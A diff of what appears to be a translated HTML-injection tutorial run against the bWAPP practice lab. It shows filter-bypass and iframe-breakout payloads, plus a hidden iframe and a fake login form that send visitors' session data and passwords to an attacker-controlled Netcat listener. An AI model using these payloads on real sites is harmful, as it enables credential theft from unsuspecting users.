@@ -147,7 +147,7 @@ login=admin&amp;register=0&amp;password=admin</code></pre>
 <pre dir="ltr"><code>Welcome &amp;lt;h1&amp;gt;nakerah2&amp;lt;/h1&amp;gt; network2</code></pre>
 <p>The difference is that the <code>&lt;&gt;</code> characters were encoded. So let's see how we can get past this filter.</p>
 <p>Let's URL-encode the payload, either with Burp or online.</p>
-<pre dir="ltr"><code>&lt;h1&gt;nakerah2&lt;/h1&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">h1</span><span class="p">&gt;</span>nakerah2<span class="p">&lt;/</span><span class="nt">h1</span><span class="p">&gt;</span></code></pre>
 <pre dir="ltr"><code>URL Encoding
 %3c%68%31%3e%6e%61%6b%65%72%61%68%32%3c%2f%68%31%3e</code></pre>
 <pre dir="ltr"><code>URL Encoding*2
@@ -173,7 +173,7 @@ login=admin&amp;register=0&amp;password=admin</code></pre>
 <p>For the POST part: when we set the platform to POST and low and fill in the fields, we see the request is now POST instead of GET. The only difference is that with GET, the variable went in the URL and was sent to the site in the request.</p>
 <img alt="Screenshot" loading="lazy" src="img-22.png" width="1071" height="372"/>
 <p>I changed it to the payload:</p>
-<pre dir="ltr"><code>&lt;h1&gt;nakerah2&lt;/h1&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">h1</span><span class="p">&gt;</span>nakerah2<span class="p">&lt;/</span><span class="nt">h1</span><span class="p">&gt;</span></code></pre>
 <p>And as usual, it worked.</p>
 <img alt="Screenshot" loading="lazy" src="img-23.png" width="1196" height="575"/>
 <p>OK, let's look at the medium level.</p>
@@ -209,7 +209,7 @@ http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
 <p>The last type for today is:</p>
 <h2 id="iframe-injection">iFrame Injection</h2>
 <p>First, what's an iframe? It's the HTML <code>&lt;iframe&gt;</code> tag, which shows a given file from the server, and it looks like this:</p>
-<pre dir="ltr"><code>&lt;iframe src="demo_iframe.htm" height="200" width="300"&gt;&lt;/iframe&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">iframe</span> <span class="na">src</span><span class="o">=</span><span class="s">&quot;demo_iframe.htm&quot;</span> <span class="na">height</span><span class="o">=</span><span class="s">&quot;200&quot;</span> <span class="na">width</span><span class="o">=</span><span class="s">&quot;300&quot;</span><span class="p">&gt;&lt;/</span><span class="nt">iframe</span><span class="p">&gt;</span></code></pre>
 <p>It's made of the file's path and its size on the screen. In our case, this is the link:</p>
 <pre dir="ltr"><code>http://192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250</code></pre>
 <img alt="Screenshot" loading="lazy" src="img-35.png" width="788" height="581"/>
@@ -230,15 +230,15 @@ http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
 <p>Hmm, as you can see, we can't print the word as long as the page's HTML isn't well-formed. So let's see what we can do here. The answer is always to keep the page's HTML valid.</p>
 <p>So I'll close the first iframe, open a new one at the end, and write my payload in the middle.</p>
 <pre dir="ltr"><code>192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250"&gt;&lt;/iframe&gt;&lt;h1&gt;nakerah&lt;/h1&gt;&lt;iframe&gt;</code></pre>
-<pre dir="ltr"><code>&lt;/div&gt;
+<pre dir="ltr"><code><span class="p">&lt;/</span><span class="nt">div</span><span class="p">&gt;</span>
 
-&lt;div id="main"&gt;
+<span class="p">&lt;</span><span class="nt">div</span> <span class="na">id</span><span class="o">=</span><span class="s">&quot;main&quot;</span><span class="p">&gt;</span>
 
-    &lt;h1&gt;iFrame Injection&lt;/h1&gt;
+    <span class="p">&lt;</span><span class="nt">h1</span><span class="p">&gt;</span>iFrame Injection<span class="p">&lt;/</span><span class="nt">h1</span><span class="p">&gt;</span>
 
-    &lt;iframe frameborder="0" src="robots.txt" height="250"&gt;&lt;/iframe&gt;&lt;h1&gt;nakerah&lt;/h1&gt;&lt;iframe&gt;" width="250"&gt;&lt;/iframe&gt;
+    <span class="p">&lt;</span><span class="nt">iframe</span> <span class="na">frameborder</span><span class="o">=</span><span class="s">&quot;0&quot;</span> <span class="na">src</span><span class="o">=</span><span class="s">&quot;robots.txt&quot;</span> <span class="na">height</span><span class="o">=</span><span class="s">&quot;250&quot;</span><span class="p">&gt;&lt;/</span><span class="nt">iframe</span><span class="p">&gt;&lt;</span><span class="nt">h1</span><span class="p">&gt;</span>nakerah<span class="p">&lt;/</span><span class="nt">h1</span><span class="p">&gt;&lt;</span><span class="nt">iframe</span><span class="p">&gt;</span>&quot; width=&quot;250&quot;&gt;<span class="p">&lt;/</span><span class="nt">iframe</span><span class="p">&gt;</span>
 
-&lt;/div&gt;</code></pre>
+<span class="p">&lt;/</span><span class="nt">div</span><span class="p">&gt;</span></code></pre>
 <img alt="Screenshot" loading="lazy" src="img-39.png" width="529" height="529"/>
 <p>That one worked too :)</p>
 <h2 id="use-html-injection-like-a-blackhat-hacker">Use HTML injection like a BlackHat Hacker</h2>
@@ -246,24 +246,24 @@ http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
 <img alt="Screenshot" loading="lazy" src="img-40.png" width="1007" height="577"/>
 <p>I started Netcat ("nc") listening for connections on port 1234, so it receives anything that comes to that port. For reference, the Kali machine's address is 192.168.1.8.</p>
 <img alt="Screenshot" loading="lazy" src="img-41.png" width="1040" height="411"/>
-<pre dir="ltr"><code>&lt;iframe src="http://192.168.1.8:1234/shell.html" height="0" width="0"&gt;&lt;/iframe&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">iframe</span> <span class="na">src</span><span class="o">=</span><span class="s">&quot;http://192.168.1.8:1234/shell.html&quot;</span> <span class="na">height</span><span class="o">=</span><span class="s">&quot;0&quot;</span> <span class="na">width</span><span class="o">=</span><span class="s">&quot;0&quot;</span><span class="p">&gt;&lt;/</span><span class="nt">iframe</span><span class="p">&gt;</span></code></pre>
 <p>And there's the payload. Now let's see the result.</p>
 <img alt="Screenshot" loading="lazy" src="img-42.png" width="1125" height="544"/>
 <p>:) As you can see, all the session information was sent to Netcat. We also got the user agent and other important information, and you'll get the data of anyone who visits the site.</p>
 <p>Let's try something better. I'll open a connection again the same way, then...</p>
 <img alt="Screenshot" loading="lazy" src="img-43.png" width="1034" height="593"/>
 <p>I changed the page and added some input fields, like username and password.</p>
-<pre dir="ltr"><code>&lt;form name="login" action="http://192.168.1.8:1234/shell.html"&gt;
-&lt;div&gt;
-    &lt;label for="username"&gt;Username:&lt;/label&gt;
-    &lt;input type="text" id="username" name="username"&gt;
-&lt;/div&gt;
-&lt;div&gt;
-    &lt;label for="pass"&gt;Password &lt;/label&gt;
-    &lt;input type="password" id="pass" name="password" &gt;
-&lt;/div&gt;
-&lt;input type="submit" value="Sign in"&gt;
-&lt;/form&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">form</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;login&quot;</span> <span class="na">action</span><span class="o">=</span><span class="s">&quot;http://192.168.1.8:1234/shell.html&quot;</span><span class="p">&gt;</span>
+<span class="p">&lt;</span><span class="nt">div</span><span class="p">&gt;</span>
+    <span class="p">&lt;</span><span class="nt">label</span> <span class="na">for</span><span class="o">=</span><span class="s">&quot;username&quot;</span><span class="p">&gt;</span>Username:<span class="p">&lt;/</span><span class="nt">label</span><span class="p">&gt;</span>
+    <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;text&quot;</span> <span class="na">id</span><span class="o">=</span><span class="s">&quot;username&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;username&quot;</span><span class="p">&gt;</span>
+<span class="p">&lt;/</span><span class="nt">div</span><span class="p">&gt;</span>
+<span class="p">&lt;</span><span class="nt">div</span><span class="p">&gt;</span>
+    <span class="p">&lt;</span><span class="nt">label</span> <span class="na">for</span><span class="o">=</span><span class="s">&quot;pass&quot;</span><span class="p">&gt;</span>Password <span class="p">&lt;/</span><span class="nt">label</span><span class="p">&gt;</span>
+    <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;password&quot;</span> <span class="na">id</span><span class="o">=</span><span class="s">&quot;pass&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;password&quot;</span> <span class="p">&gt;</span>
+<span class="p">&lt;/</span><span class="nt">div</span><span class="p">&gt;</span>
+<span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;submit&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;Sign in&quot;</span><span class="p">&gt;</span>
+<span class="p">&lt;/</span><span class="nt">form</span><span class="p">&gt;</span></code></pre>
 <img alt="Screenshot" loading="lazy" src="img-44.png" width="1249" height="561"/>
 <p>As you can see, all the data was sent to it ☺. That's why some sites pay money for a vulnerability, and other sites pay many times more for the same one.</p>
 <p>If you found a vulnerability like this in a bank, you could "borrow" :3 a user's data, and the danger is that this user has money. On another site that isn't as sensitive, you could have the same effect, but the difference is it's not a site that handles sensitive data, like a bank for example.</p>
